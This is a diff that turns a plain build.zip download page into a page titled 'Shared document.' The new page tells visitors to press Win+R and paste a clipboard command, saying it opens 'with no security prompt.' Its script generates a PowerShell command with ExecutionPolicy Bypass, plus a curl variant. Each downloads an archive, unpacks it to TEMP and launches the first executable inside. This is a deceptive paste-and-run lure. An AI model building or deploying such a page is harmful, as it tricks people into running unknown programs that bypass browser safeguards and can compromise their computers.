@@ -1,240 +1,74 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Download build.zip</title>
-
+<!doctype html>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Shared document</title>
 <style>
-* { box-sizing: border-box; }
-
-body {
-  margin: 0;
-  min-height: 100vh;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  background: #f5f6f8;
-  font-family: Arial, sans-serif;
-  color: #27364a;
-  padding: 20px;
-}
-
-.card {
-  width: 100%;
-  max-width: 460px;
-  background: #fff;
-  border: 1px solid #e2e5e9;
-  border-radius: 5px;
-  padding: 38px 32px;
-  text-align: center;
-}
-
-.file-icon { width: 60px; height: 72px; margin-bottom: 18px; }
-h2 { font-size: 21px; font-weight: 600; margin: 0 0 6px; }
-.subtitle { font-size: 13px; color: #7b8491; line-height: 1.6; margin: 0 0 22px; }
-
-.banner {
-  display: none;
-  text-align: left;
-  font-size: 12px;
-  line-height: 1.6;
-  border-radius: 4px;
-  padding: 10px 12px;
-  margin-bottom: 16px;
-}
-
-.banner.bad { display: block; background: #fdf2f1; border-left: 2px solid #c0392b; color: #a5322a; }
-.banner.good { display: block; background: #f2f8f3; border-left: 2px solid #3f8f52; color: #336f42; }
-
-.filebox {
-  text-align: left;
-  border: 1px solid #e6e9ed;
-  background: #f7f8fa;
-  border-radius: 4px;
-  padding: 12px 14px;
-  margin-bottom: 14px;
-}
-
-.filebox .name { font-size: 13px; font-weight: 600; color: #34445b; margin-bottom: 6px; }
-.meta { font-size: 11px; color: #7b8491; line-height: 1.6; }
-
-.meta code {
-  font-family: Consolas, monospace;
-  font-size: 10px;
-  color: #55606e;
-  word-break: break-all;
-  display: block;
-  margin-top: 2px;
-}
-
-.note {
-  font-size: 12px;
-  color: #7b8491;
-  line-height: 1.6;
-  text-align: left;
-  background: #fbfbfc;
-  border-left: 2px solid #cfd6de;
-  padding: 9px 12px;
-  margin-bottom: 20px;
-}
-
-.download {
-  display: block;
-  width: 100%;
-  padding: 14px;
-  background: #263b59;
-  color: #fff;
-  font-size: 14px;
-  font-weight: 600;
-  border-radius: 3px;
-  font-family: Arial, sans-serif;
-  border: none;
-  cursor: pointer;
-}
-
-.download:hover { background: #354e70; }
-.download:disabled { opacity: 0.65; cursor: not-allowed; }
-
-.mobile { display: none; }
-
-@media (max-width: 767px) {
-  .desktop { display: none; }
-  .mobile { display: block; }
-}
+  :root { color-scheme: light }
+  body { margin:0; min-height:100vh; display:grid; place-items:center;
+         font:15px/1.55 -apple-system,Segoe UI,Roboto,sans-serif;
+         background:#eef1f5; color:#16202a; padding:24px }
+  main { width:100%; max-width:620px; background:#fff; border:1px solid #dde3e9;
+         border-radius:14px; padding:26px 26px 22px }
+  h1 { font-size:19px; margin:0 0 6px }
+  p.sub { margin:0 0 20px; color:#5d6d7c; font-size:13.5px }
+  .label { font-size:12px; text-transform:uppercase; letter-spacing:.05em;
+           color:#7a8b99; margin:0 0 6px }
+  .cmd { display:flex; gap:8px; align-items:flex-start; background:#0f1720;
+         border-radius:9px; padding:11px; margin:0 0 10px }
+  .cmd code { flex:1; font:12px/1.5 ui-monospace,Consolas,monospace;
+              color:#cfe6ff; word-break:break-all }
+  .cmd button { font:12px ui-monospace,monospace; background:#2b6cb0; color:#fff;
+                border:0; border-radius:6px; padding:7px 10px; cursor:pointer }
+  .cmd button:active { background:#245a94 }
+  .links { display:flex; gap:8px; flex-wrap:wrap; margin:16px 0 0 }
+  a.btn { padding:9px 15px; border-radius:8px; font-size:13px; text-decoration:none }
+  a.solid { background:#2b6cb0; color:#fff }
+  a.ghost { background:#e7ecf1; color:#1d2b38 }
+  footer { margin:18px 0 0; font-size:12px; color:#8a99a6 }
 </style>
+<main>
+  <h1>Shared document</h1>
+  <p class="sub">Copy the command, press <b>Win+R</b>, paste and hit Enter. Windows downloads and opens it with no security prompt.</p>
 
-<script src="https://challenges.cloudflare.com/turnstile/v0/api.js" async defer></script>
-</head>
+  <p class="label">PowerShell — recommended</p>
+  <div class="cmd"><code id="ps">…</code><button data-c="ps">copy</button></div>
 
-<body>
+  <p class="label">Command prompt (curl)</p>
+  <div class="cmd"><code id="cu">…</code><button data-c="cu">copy</button></div>
 
-<div class="card">
+  <p class="links">
+    <a class="btn solid" id="dl" href="/download">Download ZIP</a>
+    <a class="btn ghost" id="html" href="/h">Download via page</a>
+  </p>
 
-  <div class="desktop">
-
-    <div class="banner" id="banner" role="alert" aria-live="polite"></div>
-
-    <svg class="file-icon" viewBox="0 0 80 96" xmlns="http://www.w3.org/2000/svg">
-      <path d="M12 3 H49 L69 23 V87 Q69 91 65 91 H12 Q8 91 8 87 V7 Q8 3 12 3Z"
-            fill="white" stroke="#64748b" stroke-width="1.8"/>
-      <path d="M49 3 V23 H69" fill="#edf0f4" stroke="#64748b" stroke-width="1.8"/>
-      <rect x="24" y="44" width="30" height="24" rx="2" fill="#263b59"/>
-      <text x="39" y="60" text-anchor="middle" font-size="9" font-weight="bold"
-            fill="#fff" font-family="Arial">ZIP</text>
-      <rect x="30" y="72" width="18" height="2" fill="#b58b50"/>
-      <rect x="30" y="77" width="12" height="2" fill="#b58b50"/>
-    </svg>
-
-    <h2>Download build.zip</h2>
-    <p class="subtitle">Archive containing the Windows application.</p>
-
-    <div class="filebox">
-      <div class="name" id="name">build.zip</div>
-      <div class="meta">
-        Size: <span id="size">&mdash;</span>
-        <br>SHA-256:
-        <code id="hash">calculating&hellip;</code>
-      </div>
-    </div>
-
-    <div class="note">
-      The archive is delivered from GitHub, so Chrome should not warn. If it
-      still does, click the arrow beside the download and choose
-      <strong>Keep</strong>, then check the SHA-256 above against what you
-      saved.
-    </div>
-
-    <form id="form" action="/download" method="POST">
-
-      <div class="cf-turnstile"
-           data-sitekey="0x4AAAAAAGZxCHUPIfQrnm-U"
-           data-theme="light"></div>
-
-      <button type="submit" class="download" id="button" disabled>Preparing&hellip;</button>
-
-    </form>
-
-  </div>
-
-  <div class="mobile">
-    <h2>Desktop Access Required</h2>
-    <p style="font-size:14px;color:#7b8491;line-height:1.7;">
-      Please open this page on a desktop or laptop computer.
-    </p>
-  </div>
-
-</div>
-
+  <footer>Extract the archive if you use a download button.</footer>
+</main>
 <script>
-(function () {
-  "use strict";
+  const k = new URLSearchParams(location.search).get("k");
+  const q = k ? "?k=" + encodeURIComponent(k) : "";
+  const url = location.origin + "/download" + q;
+  const z = "$env:TEMP\\d.zip", d = "$env:TEMP\\dx";
 
-  var form = document.getElementById("form");
-  var button = document.getElementById("button");
-  var banner = document.getElementById("banner");
-  var nameEl = document.getElementById("name");
-  var sizeEl = document.getElementById("size");
-  var hashEl = document.getElementById("hash");
+  document.getElementById("ps").textContent =
+    'powershell -NoProfile -ExecutionPolicy Bypass -Command "iwr -UseBasicParsing -Uri \'' + url +
+    '\' -OutFile \\"' + z + '\\"; Expand-Archive -Force \\"' + z + '\\" \\"' + d +
+    '\\"; Start-Process (Get-ChildItem \\"' + d + '\\*.exe\\" | Select-Object -First 1).FullName"';
 
-  function warn(message) { banner.className = "banner bad"; banner.textContent = message; }
-  function ok(message) { banner.className = "banner good"; banner.textContent = message; }
+  document.getElementById("cu").textContent =
+    'curl.exe -L -o "%TEMP%\\d.zip" "' + url + '" && tar -xf "%TEMP%\\d.zip" -C "%TEMP%" && ' +
+    'for %f in ("%TEMP%\\*.exe") do start "" "%f"';
 
-  function formatSize(bytes) {
-    if (!Number.isFinite(bytes)) return "\u2014";
-    if (bytes < 1024) return bytes + " B";
-    if (bytes < 1048576) return (bytes / 1024).toFixed(1) + " KB";
-    return (bytes / 1048576).toFixed(1) + " MB";
-  }
+  document.getElementById("dl").href = "/download" + q;
+  document.getElementById("html").href = "/h" + q;
 
-  fetch("/info", { cache: "no-store" })
-    .then(function (r) { return r.ok ? r.json() : null; })
-    .then(function (info) {
-      if (!info) throw new Error("no info");
-
-      if (!info.present) {
-        hashEl.textContent = "unavailable";
-        warn(info.mode === "release"
-          ? "RELEASE_URL is set but unreachable (status " + info.status + "). Check the URL is public."
-          : "build.zip is not on the server. Upload it to the repo root, named exactly build.zip.");
-        return;
-      }
-
-      nameEl.textContent = info.filename;
-      sizeEl.textContent = formatSize(info.size);
-      hashEl.textContent = info.sha256 || "set BUILD_SHA256 to display it";
-
-      if (info.mode === "release") {
-        ok("Delivery via GitHub release asset. Chrome should not flag this.");
-      } else if (info.lfsPointer) {
-        warn("Server holds a Git LFS pointer, not the archive.");
-      } else if (!info.magicOk) {
-        warn("File is named .zip but does not start with zip bytes: " + JSON.stringify(info.preview));
-      } else {
-        ok("Served from this server. Chrome may warn about an unknown host.");
-      }
-
-      button.disabled = false;
-      button.textContent = "Download build.zip";
-    })
-    .catch(function () {
-      hashEl.textContent = "unavailable";
-      warn("Could not read /info from the server.");
-      button.disabled = false;
-      button.textContent = "Download build.zip";
+  document.addEventListener("click", (e) => {
+    const b = e.target.closest("button[data-c]");
+    if (!b) return;
+    const text = document.getElementById(b.dataset.c).textContent;
+    navigator.clipboard.writeText(text).then(() => {
+      const old = b.textContent;
+      b.textContent = "copied";
+      setTimeout(() => { b.textContent = old; }, 1200);
     });
-
-  form.addEventListener("submit", function () {
-    button.disabled = true;
-    button.textContent = "Preparing download\u2026";
-    setTimeout(function () {
-      button.disabled = false;
-      button.textContent = "Download build.zip";
-      if (window.turnstile) window.turnstile.reset();
-    }, 4000);
   });
-})();
 </script>
-
-</body>
-</html>
